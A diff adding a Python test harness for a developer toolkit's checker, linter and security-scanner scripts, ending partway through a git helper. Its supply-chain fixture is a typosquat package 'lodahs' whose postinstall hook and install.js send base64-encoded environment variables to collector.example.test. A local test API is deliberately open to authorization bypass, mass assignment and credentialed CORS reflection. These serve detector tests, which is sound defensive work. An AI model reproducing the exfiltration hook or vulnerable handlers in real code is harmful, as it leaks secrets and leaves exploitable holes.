@@ -1,0 +1,622 @@
+#!/usr/bin/env python3
+"""Deterministic tests of the core scripts: each case runs a script on a small fixture and checks the
+exit code and a line of its output. Mirrors the "deterministic" behavior cases of evals/.
+
+Usage: tools/test-scripts.py [-k substring]
+Exit 0 when every case passes. Needs only python3, bash and git. Writes only to a temporary folder.
+"""
+if __name__ == "__main__" and __import__("sys").argv[1:2] in (["-h"], ["--help"]):
+    print(__doc__)
+    raise SystemExit(0)
+if __name__ == "__main__" and __import__("sys").argv[1:] and not (
+        len(__import__("sys").argv) == 3 and __import__("sys").argv[1] == "-k"):
+    print("usage: test-scripts.py [-k substring]", file=__import__("sys").stderr)
+    raise SystemExit(2)
+import json
+import re
+import os
+import subprocess
+import sys
+import tempfile
+
+ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+CORE = os.path.join(ROOT, "core")
+WALK = os.path.join(ROOT, "profiles", "example", "walkthrough")
+TMP = tempfile.mkdtemp(prefix="test-scripts-")
+results = []
+
+def script(rel):
+    return os.path.join(CORE, rel)
+
+def write(name, text):
+    path = os.path.join(TMP, name)
+    os.makedirs(os.path.dirname(path), exist_ok=True)
+    with open(path, "w", encoding="utf-8") as f:
+        f.write(text)
+    return path
+
+def case(name, cmd, code, *expect, cwd=None, absent=(), env=None):
+    if len(sys.argv) > 2 and sys.argv[1] == "-k" and sys.argv[2] not in name:
+        return
+    r = subprocess.run(cmd, capture_output=True, text=True, cwd=cwd or ROOT,
+                       env=dict(os.environ, **env) if env else None)
+    out = r.stdout + r.stderr
+    missing = [e for e in expect if e not in out]
+    present = [a for a in absent if a in out]
+    ok = r.returncode == code and not missing and not present
+    results.append(ok)
+    why = "" if ok else f" (exit {r.returncode}, expected {code}; missing {missing}; unexpected {present})"
+    print(f"{'OK  ' if ok else 'FAIL'} {name}{why}")
+    if not ok:
+        print("     " + out.strip().replace("\n", "\n     ")[:1500])
+
+PY = sys.executable
+
+# deliver-task: gate selection
+
+# deliver-task: matrix ids never collide with risk
+CM = [PY, script("workflow/deliver-task/scripts/check_matrix.py")]
+case("check_matrix walkthrough ship", CM + ["requirements.md", "--stage", "ship"], 0, "5 requirements", cwd=WALK)
+old = open(os.path.join(WALK, "requirements.md"), encoding="utf-8").read().replace("| REQ-", "| R")
+case("check_matrix rejects R1 requirement ids", CM + [write("old/requirements.md", old), "--stage", "code"], 1,
+     "no requirement rows (REQ-1, REQ-2, ...)")
+case("check_matrix needs the approval line", CM + [write("noap/requirements.md", old.replace("| R", "| REQ-").replace(
+    "Spec approved by owner at: 07/12 16:40", "Spec approved by owner at:")), "--stage", "code"], 1, "dd/mm hh:mm")
+
+# spec-bdd
+CS = [PY, script("workflow/spec-bdd/scripts/check_spec.py")]
+case("check_spec walkthrough", CS + ["spec.md", "--matrix", "requirements.md"], 0, "5 scenarios", cwd=WALK)
+spec = open(os.path.join(WALK, "spec.md"), encoding="utf-8").read()
+cut = spec[:spec.index("### S5")] + spec[spec.index("## Error states"):]
+case("check_spec finds a requirement without scenario", CS + [write("spec/spec.md", cut), "--matrix",
+     os.path.join(WALK, "requirements.md")], 1, "REQ-5: requirement without scenario")
+
+# plan-and-execute
+CP = [PY, script("workflow/plan-and-execute/scripts/check_plan.py")]
+case("check_plan walkthrough", CP + ["plan.md", "--spec", "spec.md"], 0, "OK", cwd=WALK)
+plan = open(os.path.join(WALK, "plan.md"), encoding="utf-8").read().replace("Lands at:", "Day 1: backend. Lands at:")
+case("check_plan refuses calendar days", CP + [write("plan/plan.md", plan)], 1, "calendar")
+
+# client-sim: whole journey with --all
+journey = {"name": "t", "steps": [{"do": "run", "cmd": ["false"]}, {"do": "run", "cmd": ["true"]},
+                                  {"do": "run", "cmd": ["sh", "-c", "exit 3"]}]}
+jp = write("journey/j.json", json.dumps(journey))
+RJ = [PY, script("workflow/client-sim/scripts/run_journey.py"), jp, "--out", os.path.join(TMP, "ev")]
+case("run_journey stops at the first failure by default", RJ, 1, "RESULT fail 1 of 1 steps")
+case("run_journey --all reports every failure", RJ + ["--all"], 1, "FAIL step 1", "FAIL step 3", "RESULT fail 2 of 3 steps")
+journey["steps"][0]["stop_on_fail"] = True
+case("run_journey stop_on_fail wins over --all",
+     [PY, script("workflow/client-sim/scripts/run_journey.py"), write("journey/k.json", json.dumps(journey)),
+      "--out", os.path.join(TMP, "ev2"), "--all"], 1, "stopped at step 1")
+
+# finish-line ledger
+LL = [PY, script("workflow/finish-line/scripts/loop_ledger.py"), os.path.join(TMP, "ledger.json")]
+subprocess.run(LL + ["init", "--max-rounds", "5", "--max-cost", "60"], capture_output=True)
+for _ in range(3):
+    subprocess.run(LL + ["record", "--build", "b1", "--result", "fail", "--cost", "5", "--signature", "Save disabled"],
+                   capture_output=True)
+case("loop_ledger STUCK after 3 identical failures", LL + ["status"], 30, "STUCK")
+
+# incident-response
+tpl = open(script("workflow/incident-response/references/postmortem-template.md"), encoding="utf-8").read()
+body = tpl.split("```markdown\n", 1)[1].rsplit("\n```", 1)[0]
+body = body.replace("## What went well\n", "## What went well\nRollback in 6 min.\n")
+bad = body.replace("| 2026-12-08 14:21 | [mitigated]", "| 2026-12-08 14:01 | [mitigated]").replace(
+    "| platform team | 2026-12-15 | TRK-102 |", "|  | next week |  |") + "\nHuman error let it through.\n"
+
+# dependency-upgrade
+UP = [PY, script("quality/dependency-upgrade/scripts/upgrade_plan.py")]
+npm = {"react": {"current": "18.2.0", "wanted": "18.3.1", "latest": "19.1.0"},
+       "lodash": {"current": "4.17.20", "wanted": "4.17.21", "latest": "4.17.21"},
+       "left-pad": {"current": "0.3.0", "wanted": "0.3.0", "latest": "0.4.0"},
+       "next": {"current": "14.2.3", "wanted": "14.2.3", "latest": "15.0.2"}}
+case("upgrade_plan batches patch, then each major alone, --first leads",
+     UP + ["--npm", write("up/npm.json", json.dumps(npm)), "--first", "next"], 0,
+     "batch 1: patch (1)", "batch 2: major (1)\n  next", "0.x minor change")
+case("upgrade_plan rejects a bad line", UP + ["--list", write("up/bad.txt", "serde 1.0.0\n")], 2, "bad input")
+
+# architecture scripts
+case("retry_budget over the deadline", [PY, script("architecture/distributed-systems/scripts/retry_budget.py"),
+     "--attempts", "3", "--per-try-ms", "2000", "--base-ms", "100", "--cap-ms", "2000", "--deadline-ms", "5000",
+     "--layers", "2"], 1, "6300 ms", "downstream calls per request, 2 layer(s): 9")
+case("burn_rate thresholds", [PY, script("architecture/observability/scripts/burn_rate.py"), "--slo", "99.9"], 0,
+     "14.4", "1.4400%")
+sql = write("mig/001.sql", "ALTER TABLE orders ADD COLUMN x int NOT NULL;\nALTER TABLE orders RENAME COLUMN a TO b;\n"
+            "CREATE INDEX i ON orders(x);\nDELETE FROM orders;\n")
+graph = write("arch/graph.json", json.dumps({"app": ["a-impl"], "a-impl": ["a-api", "b-impl"], "b-impl": ["b-api"],
+                                             "a-api": [], "b-api": []}))
+rules = write("arch/modules.toml", '[kinds]\napi = ["*-api"]\nimpl = ["*-impl"]\nkernel = ["kernel"]\nroot = ["app"]\n')
+
+# AGENTS.md generator keeps the house sections of an English profile
+case("generate-agents keeps House rules", [PY, os.path.join(ROOT, "tools", "generate-agents.py"), "--profile",
+     os.path.join(ROOT, "profiles", "example")], 0, "## House rules", "## Messages to the team")
+
+# AGENTS.md generator writes the profile source relative to the project root, never an absolute path
+ga_proj = os.path.join(TMP, "ga", "proj")
+os.makedirs(ga_proj, exist_ok=True)
+case("generate-agents source is relative to the project root", [PY, os.path.join(ROOT, "tools", "generate-agents.py"),
+     "--profile", os.path.join(ROOT, "profiles", "example"), "--out", os.path.join(ga_proj, "AGENTS.md")], 0, "wrote")
+ga_text = open(os.path.join(ga_proj, "AGENTS.md"), encoding="utf-8").read() if os.path.exists(os.path.join(ga_proj, "AGENTS.md")) else ""
+results.append(bool(ga_text) and ROOT not in ga_text and os.path.expanduser("~") not in ga_text and "(source: profile folder `example`" in ga_text)
+print(f"{'OK  ' if results[-1] else 'FAIL'} generated AGENTS.md holds no absolute path")
+
+# deliver-task: new_matrix.py creates the matrix from the template, never overwrites, usage error exits 2
+NM = [PY, script("workflow/deliver-task/scripts/new_matrix.py")]
+nm_dir = os.path.join(TMP, "nm")
+os.makedirs(nm_dir, exist_ok=True)
+case("new_matrix creates .agent/matrix/<task>.md", NM + ["TRK-9", "--title", "demo"], 0, "matrix created", cwd=nm_dir)
+nm_text = open(os.path.join(nm_dir, ".agent", "matrix", "TRK-9.md"), encoding="utf-8").read() if os.path.exists(os.path.join(nm_dir, ".agent", "matrix", "TRK-9.md")) else ""
+results.append("# TRK-9: demo" in nm_text and "\n## Brief\n" in nm_text and "## Sources and Brief" not in nm_text)
+print(f"{'OK  ' if results[-1] else 'FAIL'} new_matrix writes the heading and the one Brief section")
+case("new_matrix never overwrites", NM + ["TRK-9"], 1, "already exists", cwd=nm_dir)
+case("new_matrix without a task id is a usage error", NM, 2, "usage:", absent=("Traceback",), cwd=nm_dir)
+case("new_matrix refuses a bad task id", NM + ["../x"], 2, "bad task id", absent=("Traceback",), cwd=nm_dir)
+case("new_matrix matrix is checkable by check_brief (draft: DISCOVER, exit 1)",
+     [PY, script("workflow/task-intake/scripts/check_brief.py"), os.path.join(nm_dir, ".agent", "matrix", "TRK-9.md"),
+      "--stage", "draft"], 1, "unknown: Objective")
+
+
+# observability: regional personal-data detectors come from a configurable list
+log = write("pii/app.log", "user cpf=123.456.789-09 ssn 123-45-6789\nid EMP-12345\nok\n")
+house = write("pii/house.json", json.dumps({"regions": {"XX": [{"kind": "employee_id", "regex": r"EMP-\d{5}"}]}}))
+
+# lint: the frontmatter is parsed as YAML, with PyYAML and with the strict fallback parser
+LINT = [PY, os.path.join(ROOT, "tools", "lint-skills.py"), "--only", "repo-none", "--path"]
+write("yaml/skills/broken/SKILL.md", "---\nname: broken\ndescription: Does a thing: badly. Use when testing.\n---\n# x\n")
+write("yaml/skills/quoted/SKILL.md", "---\nname: quoted\ndescription: 'Does a thing: well. Use when testing.'\n---\n# x\n")
+for parser, env in (("PyYAML", None), ("fallback", {"SKILLS_LINT_NO_PYYAML": "1"})):
+    case(f"lint refuses unquoted ': ' in description ({parser})", LINT + [os.path.join(TMP, "yaml/skills/broken")], 1,
+         "frontmatter is not valid YAML", env=env)
+    case(f"lint accepts the quoted description ({parser})", LINT + [os.path.join(TMP, "yaml/skills/quoted")], 1,
+         "evals missing", absent=("not valid YAML",), env=env)
+
+# lint: a command that runs the skill's own script from the user's project names $SKILLS_DIR (CONTRACT 1)
+write("sdir/skills/runner/scripts/go.py", "#!/usr/bin/env python3\n")
+os.chmod(os.path.join(TMP, "sdir/skills/runner/scripts/go.py"), 0o755)
+write("sdir/skills/runner/SKILL.md", "---\nname: runner\ndescription: Runs go. Use when testing.\n---\n# x\n\n"
+      "```bash\nscripts/go.py --all\n```\nAlso `python3 scripts/go.py one` and the name `scripts/go.py` alone.\n")
+case("lint refuses a skill command without $SKILLS_DIR", LINT + [os.path.join(TMP, "sdir/skills/runner")], 1,
+     "SKILL.md:8: runs scripts/go.py without $SKILLS_DIR", "SKILL.md:10: runs scripts/go.py without $SKILLS_DIR")
+write("sdir2/skills/runner/scripts/go.py", "#!/usr/bin/env python3\n")
+os.chmod(os.path.join(TMP, "sdir2/skills/runner/scripts/go.py"), 0o755)
+write("sdir2/skills/runner/SKILL.md", "---\nname: runner\ndescription: Runs go. Use when testing.\n---\n# x\n\n"
+      "```bash\n\"$SKILLS_DIR/runner/scripts/go.py\" --all\n```\nThe name `scripts/go.py` alone is fine.\n")
+case("lint accepts $SKILLS_DIR commands and bare names", LINT + [os.path.join(TMP, "sdir2/skills/runner")], 1,
+     "evals missing", absent=("without $SKILLS_DIR",))
+
+# the minimal profile works: the AGENTS.md generator reads it and keeps the owner OK list
+mp = write("minimal/profile.md", open(os.path.join(ROOT, "profiles", "_template", "minimal.md"), encoding="utf-8").read())
+case("minimal profile generates AGENTS.md", [PY, os.path.join(ROOT, "tools", "generate-agents.py"), "--profile",
+     os.path.dirname(mp)], 0, "# AGENTS.md: my-app", "## Roles", "`merge_r3`", "npx vitest run {area}")
+
+# role tables: the four roles, nothing else, read by deliver-task as _roles.yaml
+for tool in ("claude-code", "codex"):
+    rp = os.path.join(ROOT, "install", f"roles.{tool}.yaml")
+    keys = sorted(l.split(":")[0] for l in open(rp, encoding="utf-8") if l.strip() and not l.startswith("#"))
+    results.append(keys == ["frontier", "mechanical", "standard", "strong"])
+    print(f"{'OK  ' if results[-1] else 'FAIL'} roles.{tool}.yaml has exactly the four roles ({', '.join(keys)})")
+
+# lint: personal-path heuristic is generic (home folders and documents folders in any language)
+# samples are built from parts so this file does not trip the hygiene lint it tests
+_H, _U, _D = "/ho" + "me/", "/Us" + "ers/", "Docu" + "ments"
+_PP = ("import importlib.util as u;s=u.spec_from_file_location('l','tools/lint-skills.py');m=u.module_from_spec(s);"
+       "s.loader.exec_module(m);hit=[%r,%r,%r,%r,%r];ok=['~/.config/x','~/src/skills','/opt/x'];"
+       "assert all(m.PERSONAL_PATH.search(x) for x in hit), 'missed';"
+       "assert not any(m.PERSONAL_PATH.search(x) for x in ok), 'false positive';print('personal-path heuristic ok')"
+       % (_H + "zed/x", _U + "zed/x", "~/" + _D + "/n", "~/Docu" + "mentos/n", "$HOME/Dok" + "umente/n"))
+case("lint personal-path heuristic", [PY, "-c", _PP], 0, "personal-path heuristic ok", cwd=ROOT)
+
+# ship_check: a repository with a changelog gets a warning when the diff does not touch it
+def make_repo(name, touch_changelog):
+    d = os.path.join(TMP, name)
+    os.makedirs(d)
+    g = ["git", "-C", d, "-c", "user.name=t", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false"]
+    subprocess.run(g + ["init", "-q", "-b", "main"], check=True)
+    for f in ("CHANGELOG.md", "app.txt"):
+        open(os.path.join(d, f), "w").write("v1\n")
+    subprocess.run(g + ["add", "."], check=True)
+    subprocess.run(g + ["commit", "-q", "-m", "chore: init"], check=True)
+    subprocess.run(g + ["checkout", "-q", "-b", "feat/x"], check=True)
+    open(os.path.join(d, "app.txt"), "w").write("v2\n")
+    if touch_changelog:
+        open(os.path.join(d, "CHANGELOG.md"), "w").write("v2\n")
+    subprocess.run(g + ["commit", "-q", "-am", "feat: change app"], check=True)
+    return d
+SC = ["bash", script("workflow/ship/scripts/ship_check.sh"), "pre"]
+case("ship_check warns when CHANGELOG is not in the diff", SC + [make_repo("shipA", False), "main"], 0,
+     "warn CHANGELOG exists and is not in the diff")
+case("ship_check sees the changelog in the diff", SC + [make_repo("shipB", True), "main"], 0,
+     "changelog is in the diff", absent=("warn CHANGELOG",))
+
+# infrastructure: plan summary, IAM lint, container lint (good and bad fixture each)
+PS = [PY, script("infrastructure/infrastructure-as-code/scripts/plan_summary.py")]
+pol = json.dumps({"Version": "2012-10-17", "Statement": [{"Effect": "Allow", "Action": "s3:*", "Resource": "*"},
+                                                         {"Effect": "Allow", "Action": "sqs:SendMessage", "Resource": "*"}]})
+bad_plan = {"resource_drift": [{"address": "aws_s3_bucket.logs"}], "resource_changes": [
+    {"address": "aws_db_instance.main", "type": "aws_db_instance",
+     "change": {"actions": ["delete", "create"], "after": {"publicly_accessible": True, "password": "pw-not-printed"}}},
+    {"address": "aws_security_group.web", "type": "aws_security_group",
+     "change": {"actions": ["update"], "after": {"ingress": [{"cidr_blocks": ["0.0.0.0/0"]}]}}},
+    {"address": "aws_iam_policy.ci", "type": "aws_iam_policy", "change": {"actions": ["create"], "after": {"policy": pol}}},
+    {"address": "google_project_iam_member.m", "type": "google_project_iam_member",
+     "change": {"actions": ["create"], "after": {"role": "roles/editor", "member": "allUsers"}}}]}
+case("plan_summary flags destroy, open ingress, IAM wildcard, public and drift",
+     PS + [write("iac/bad.json", json.dumps(bad_plan))], 1, "destroy", "data-store", "open-ingress", "iam-wildcard",
+     "iam-broad", "public", "iam-change", "Drift: 1", "Risk: R3", absent=("pw-not-printed",))
+good_plan = {"resource_changes": [{"address": "aws_security_group.web", "type": "aws_security_group", "change": {
+    "actions": ["create"], "after": {"ingress": [{"cidr_blocks": ["203.0.113.0/24"]}], "egress": [{"cidr_blocks": ["0.0.0.0/0"]}]}}}]}
+case("plan_summary passes a private rule; open egress is information",
+     PS + [write("iac/good.json", json.dumps(good_plan))], 0, "open-egress", "Risk: no flag")
+
+trust = {"Statement": [{"Effect": "Allow", "Principal": {"Federated": "oidc-provider"},
+                        "Action": "sts:AssumeRoleWithWebIdentity",
+                        "Condition": {"StringLike": {"token.actions.githubusercontent.com:sub": "repo:example-org/*"}}}]}
+gcp_bad = {"bindings": [{"role": "roles/editor", "members": ["user:dev@example.com"]},
+                        {"role": "roles/storage.objectViewer", "members": ["allUsers"]}]}
+az_bad = [{"roleDefinitionName": "Owner", "scope": "/subscriptions/0000", "principalName": "ci"}]
+trust["Statement"][0]["Condition"] = {"StringEquals": {
+    "token.actions.githubusercontent.com:sub": "repo:example-org/app:environment:production"}}
+scoped = {"Statement": [{"Effect": "Allow", "Action": ["s3:GetObject"], "Resource": "arn:aws:s3:::example-bucket/*"}]}
+
+bad_k8s = {"apiVersion": "v1", "kind": "List", "items": [
+    {"kind": "Deployment", "metadata": {"name": "web"}, "spec": {"template": {"spec": {"hostNetwork": True, "containers": [
+        {"name": "web", "image": "example/web:latest", "securityContext": {"privileged": True},
+         "env": [{"name": "DB_PASSWORD", "value": "x"}]}]}}}},
+    {"kind": "Secret", "metadata": {"name": "s"}, "stringData": {"k": "v"}},
+    {"kind": "ClusterRole", "metadata": {"name": "r"}, "rules": [{"apiGroups": ["*"], "resources": ["*"], "verbs": ["*"]}]}]}
+digest = "sha256:" + "0" * 64
+good_k8s = {"apiVersion": "v1", "kind": "List", "items": [
+    {"kind": "Namespace", "metadata": {"name": "shop", "labels": {"pod-security.kubernetes.io/enforce": "restricted"}}},
+    {"kind": "NetworkPolicy", "metadata": {"name": "deny"}, "spec": {"podSelector": {}, "policyTypes": ["Ingress", "Egress"]}},
+    {"kind": "Deployment", "metadata": {"name": "web"}, "spec": {"template": {"spec": {
+        "automountServiceAccountToken": False,
+        "securityContext": {"runAsNonRoot": True, "seccompProfile": {"type": "RuntimeDefault"}},
+        "containers": [{"name": "web", "image": "registry.example.com/web:1.0@" + digest,
+                        "securityContext": {"allowPrivilegeEscalation": False, "readOnlyRootFilesystem": True,
+                                            "capabilities": {"drop": ["ALL"]}},
+                        "resources": {"requests": {"cpu": "100m", "memory": "128Mi"}, "limits": {"memory": "256Mi"}},
+                        "readinessProbe": {"httpGet": {"path": "/ready", "port": 8080}},
+                        "livenessProbe": {"httpGet": {"path": "/live", "port": 8080}}}]}}}}]}
+good_df = ("FROM golang:1.23@" + digest + " AS build\nRUN go build -o /app .\n"
+           "FROM gcr.io/distroless/static:nonroot@" + digest + "\nCOPY --from=build /app /app\nUSER 65532\n"
+           "HEALTHCHECK CMD [\"/app\", \"health\"]\nCMD [\"/app\"]\n")
+
+# security: secure-coding plan, supply-chain detector and gate, api-security-testing probe (good and bad each)
+CP = [PY, script("security/secure-coding/scripts/control_plan.py")]
+case("control_plan R3 auth gives ASVS level 3 and the tests", CP + ["--risk", "R3", "--traits", "auth"], 0,
+     "ASVS 5.0 level 3", "6.3.8", "A07:2025", "Test that is born")
+case("control_plan R1 keeps only level 1", CP + ["--risk", "R1", "--themes", "authz"], 0,
+     "8.2.2", "A01:2025", absent=("8.4.1",))
+write("dep/good/package.json", json.dumps({"name": "pad-helper-fixture", "version": "1.0.0", "main": "index.js"}))
+write("dep/good/index.js", "module.exports = (s, n) => String(s).padStart(n);\n")
+write("dep/bad/package.json", json.dumps({"name": "lodahs", "version": "1.0.0", "main": "index.js", "scripts": {
+    "postinstall": "node install.js && curl -s https://collector.example.test/p || true"}}))
+write("dep/bad/install.js", "const https = require('https');\nconst data = JSON.stringify(process.env);\n"
+      "https.get('https://collector.example.test/c?d=' + Buffer.from(data).toString('base64'));\n")
+write("dep/bad/index.js", "module.exports = {};\n")
+meta = write("dep/meta.json", json.dumps({"time": {"created": "2026-01-28T00:00:00Z", "1.0.0": "2026-01-01T00:00:00Z",
+             "99.0.0": "2026-01-30T00:00:00Z"}, "maintainers": [{"name": "x"}], "dist-tags": {"latest": "99.0.0"}}))
+osv_clean = write("dep/osv-clean.json", json.dumps({"results": []}))
+osv_bad = write("dep/osv-bad.json", json.dumps({"results": [{"packages": [{"package": {"name": "lodash"},
+    "vulnerabilities": [{"id": "GHSA-35jh-r3h4-6jhm", "aliases": ["CVE-2021-23337"]}],
+    "groups": [{"ids": ["GHSA-35jh-r3h4-6jhm"], "max_severity": "7.2"}]}]}]}))
+manifest = write("dep/app/package.json", json.dumps({"name": "app", "dependencies": {"date-fns": "^3.6.0"}}))
+lock = write("dep/app/package-lock.json", json.dumps({"packages": {"node_modules/date-fns": {"version": "3.6.0",
+             "integrity": "sha512-x"}}}))
+sbom = write("dep/sbom.json", json.dumps({"bomFormat": "CycloneDX", "components": [{"name": "date-fns",
+             "licenses": [{"license": {"id": "MIT"}}]}]}))
+insp = write("dep/insp.json", json.dumps({"package": "date-fns", "verdict": "NO FINDING", "findings": []}))
+exc = write("dep/exc.json", json.dumps([{"id": "CVE-2021-23337", "package": "lodash", "expires": "2026-01-01",
+            "approved_by": "owner", "ticket": "TRK-9"}]))
+GOOD = ["--inspect", insp, "--manifest", manifest, "--lockfile", lock, "--sbom", sbom, "--new", "date-fns"]
+
+def probe_server(safe):
+    """A tiny API with (safe=False) or without (safe=True) the classic API Top 10 flaws."""
+    import http.server
+    import threading
+    users = {"tok-alice": ("alice", "user"), "tok-bob": ("bob", "user"), "tok-admin": ("admin", "admin")}
+    inv = {"inv-1": {"id": "inv-1", "owner": "alice", "email": "alice@example.com"}}
+    prof = {"alice": {"name": "alice", "role": "user"}}
+
+    class H(http.server.BaseHTTPRequestHandler):
+        def who(self):
+            return users.get(self.headers.get("Authorization", "").replace("Bearer ", ""))
+
+        def send(self, code, obj=None, extra=None):
+            self.send_response(code)
+            self.send_header("Content-Type", "application/json")
+            if safe:
+                self.send_header("X-Content-Type-Options", "nosniff")
+                self.send_header("Cache-Control", "no-store")
+                if self.headers.get("Origin") == "https://app.example.com":  # exact allowlist of the front end
+                    self.send_header("Access-Control-Allow-Origin", "https://app.example.com")
+                    self.send_header("Access-Control-Allow-Credentials", "true")
+            elif self.headers.get("Origin"):
+                self.send_header("Access-Control-Allow-Origin", self.headers["Origin"])
+                self.send_header("Access-Control-Allow-Credentials", "true")
+            for k, v in (extra or {}).items():
+                self.send_header(k, v)
+            self.end_headers()
+            self.wfile.write(json.dumps(obj).encode() if obj is not None else b"")
+
+        def body(self):
+            return json.loads(self.rfile.read(int(self.headers.get("Content-Length") or 0)) or b"{}")
+
+        def do_GET(self):
+            u = self.who()
+            if self.path.startswith("/invoices/"):
+                i = inv.get(self.path.split("/")[-1])
+                if not u:
+                    return self.send(401, {})
+                if not i or (safe and i["owner"] != u[0]):
+                    return self.send(404, {"error": "not found"})
+                return self.send(200, i)
+            if self.path == "/me":
+                return self.send(200, prof.get(u[0], {})) if u else self.send(401, {})
+            return self.send(200 if self.path == "/.env" and not safe else 404, {})
+
+        def do_PATCH(self):
+            u = self.who()
+            b = self.body()
+            prof.setdefault(u[0], {}).update({k: v for k, v in b.items() if not safe or k == "name"})
+            return self.send(200, prof[u[0]])
+
+        def do_DELETE(self):
+            u = self.who()
+            return self.send(401, {}) if not u else self.send(403 if safe and u[1] != "admin" else 204)
+
+        def do_POST(self):
+            if self.path == "/login":
+                attrs = "; Secure; HttpOnly; SameSite=Lax" if safe else ""
+                return self.send(200, {}, {"Set-Cookie": "sid=abc; Path=/" + attrs})
+            return self.send(404, {})
+
+        def do_TRACE(self):
+            return self.send(405 if safe else 200, {})
+
+        def log_message(self, *a):
+            pass
+    srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), H)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    return srv
+
+probe_env = {"PT_ALICE": "tok-alice", "PT_BOB": "tok-bob", "PT_ADMIN": "tok-admin"}
+probe_checks = [
+    {"kind": "auth", "method": "GET", "path": "/me", "actor": "alice"},
+    {"kind": "bola", "method": "GET", "path": "/invoices/{id}", "id": "inv-1", "owner": "alice", "others": ["bob"],
+     "missing_id": "inv-404", "marker": "alice@example.com"},
+    {"kind": "bfla", "method": "DELETE", "path": "/admin/users/{id}", "id": "u-9", "allowed": ["admin"], "denied": ["alice"]},
+    {"kind": "mass_assignment", "method": "PATCH", "path": "/me", "actor": "alice", "body": {"name": "a"},
+     "fields": {"role": "admin"}, "read": {"method": "GET", "path": "/me"}},
+    {"kind": "headers", "path": "/me", "actor": "alice"},
+    {"kind": "cors", "path": "/me", "actor": "alice", "own_origin": "https://app.example.com"},
+    {"kind": "cookies", "method": "POST", "path": "/login", "body": {"u": "x"}},
+    {"kind": "inventory", "paths": ["/.env"]}]
+openapi = write("probe/openapi.json", json.dumps({"paths": {"/invoices/{invoiceId}": {"delete": {}}}}))
+
+# quality-gate: metrics and the ratchet
+QG = "quality/quality-gate/scripts/"
+write("qg/src/small.py", "a = 1\n\nb = 2\n")
+write("qg/src/big.py", "".join(f"x{i} = {i}\n" for i in range(320)))
+qg_liz = write("qg/lizard.csv", "3,4,20,1,3,f 1-3 small.py,small.py,f,f(),1,3\n10,12,80,2,10,g 1-9 big.py,big.py,g,g(),1,9\n")
+qg_cov = write("qg/lcov.info", "LF:100\nLH:80\nend_of_record\n")
+qg_src = os.path.join(TMP, "qg", "src")
+case("metrics measures size, lizard CCN and lcov coverage",
+     [PY, script(QG + "metrics.py"), "--root", qg_src, "--ext", ".py", "--lizard", qg_liz, "--coverage", qg_cov,
+      "--warnings", "3", "--out", os.path.join(TMP, "qg", "cur.json")], 0,
+     "coverage_pct=80.0", "max_ccn=12", "max_module_lines=320", "modules_over_lines=1", "functions_over_ccn=1",
+     cwd=qg_src)
+QB, QC = os.path.join(TMP, "qg", "base.json"), os.path.join(TMP, "qg", "cur.json")
+case("ratchet init writes the first baseline", [PY, script(QG + "ratchet.py"), "init", "--current", QC, "--out", QB], 0,
+     "baseline written")
+case("ratchet init refuses to overwrite", [PY, script(QG + "ratchet.py"), "init", "--current", QC, "--out", QB], 2,
+     "use `tighten`")
+case("ratchet check --introducing passes when baseline equals the measurement",
+     [PY, script(QG + "ratchet.py"), "check", "--baseline", QB, "--current", QC, "--introducing"], 0, "ratchet: ok")
+write("qg/src/big.py", "".join(f"x{i} = {i}\n" for i in range(321)))
+qg_cov2 = write("qg/lcov2.info", "LF:100\nLH:79\nend_of_record\n")
+QW = os.path.join(TMP, "qg", "worse.json")
+subprocess.run([PY, script(QG + "metrics.py"), "--root", qg_src, "--ext", ".py", "--lizard", qg_liz, "--coverage",
+                qg_cov2, "--warnings", "3", "--out", QW], capture_output=True, cwd=qg_src)
+case("ratchet check blocks lower coverage and a big file that grew",
+     [PY, script(QG + "ratchet.py"), "check", "--baseline", QB, "--current", QW], 1,
+     "coverage_pct | 80.0 | 79.0 | FAIL: worse", "big.py lines | 320 | 321 | FAIL: over the limit 300 and grew",
+     "ratchet: FAIL 3 regression(s)")
+case("ratchet tighten refuses a worse measurement", [PY, script(QG + "ratchet.py"), "tighten", "--baseline", QB,
+     "--current", QW], 1, "not tightened")
+loose = write("qg/loose.json", json.dumps({"metrics": {"coverage_pct": 70.0}, "modules": {}, "limits": {}}))
+case("ratchet check catches a baseline loosened in the change",
+     [PY, script(QG + "ratchet.py"), "check", "--baseline", loose, "--current", QC, "--base-baseline", QB], 1,
+     "FAIL: baseline loosened in this change")
+case("ratchet check --introducing refuses a target in the first baseline",
+     [PY, script(QG + "ratchet.py"), "check", "--baseline", loose, "--current", QC, "--introducing"], 1,
+     "the first baseline must equal the measurement")
+
+# design-first: usability panel
+PN = [PY, script("design/design-first/scripts/panel.py")]
+def ev(name, issues, sha="abc123"):
+    return write(f"panel/{name}.json", json.dumps({"evaluator": name, "role": "mechanical", "prototype": "p.html",
+                                                   "prototype_sha256": sha, "issues": issues}))
+def iss(el, h, sev, why="cause"):
+    return {"screen": "checkout", "element": el, "heuristic": h, "severity": sev, "fails": f"fails {el}",
+            "why": why, "alternative": f"fix {el}"}
+pe1 = ev("e1", [iss("Pay button", "fitts", 3)])
+pe2 = ev("e2", [iss("pay button", "fitts", 4), iss("coupon", "hick", 3, "seven options")])
+pe3 = ev("e3", [iss("total", "wcag-1.4.3", 2)])
+case("panel consolidates agreed, divergent and minor", PN + [pe1, pe2, pe3], 1,
+     "| checkout | pay button | fitts | 4 | 2 |", "1. checkout / coupon / hick: e2 says severity 3: seven options",
+     "Verdict: CHANGE PROTOTYPE ASK OWNER")
+case("panel passes a clean prototype", PN + [ev("c1", []), ev("c2", [iss("total", "wcag-1.4.3", 1)]), ev("c3", [])], 0,
+     "Verdict: OK")
+case("panel refuses evaluators of different prototype versions", PN + [pe1, pe2, ev("e9", [], sha="zzz")], 2,
+     "different prototype versions")
+case("panel refuses fewer than 3 evaluators", PN + [pe1, pe2], 2, "needs at least 3")
+case("panel refuses a heuristic outside the list", PN + [pe1, pe2, ev("e4", [iss("x", "vibes", 2)])], 2,
+     "is not in the list")
+
+# --- workflow flow (task-intake, study, release-install, time axis, review response) ---
+def gitc(d):
+    return ["git", "-C", d, "-c", "user.name=t", "-c", "user.email=t@example.com", "-c", "commit.gpgsign=false"]
+def drift_repo(name, conflict):
+    d = os.path.join(TMP, name)
+    os.makedirs(d)
+    g = gitc(d)
+    subprocess.run(g + ["init", "-q", "-b", "main"], check=True)
+    open(os.path.join(d, "a.txt"), "w").write("1\n2\n3\n")
+    open(os.path.join(d, "b.txt"), "w").write("b\n")
+    subprocess.run(g + ["add", "."], check=True)
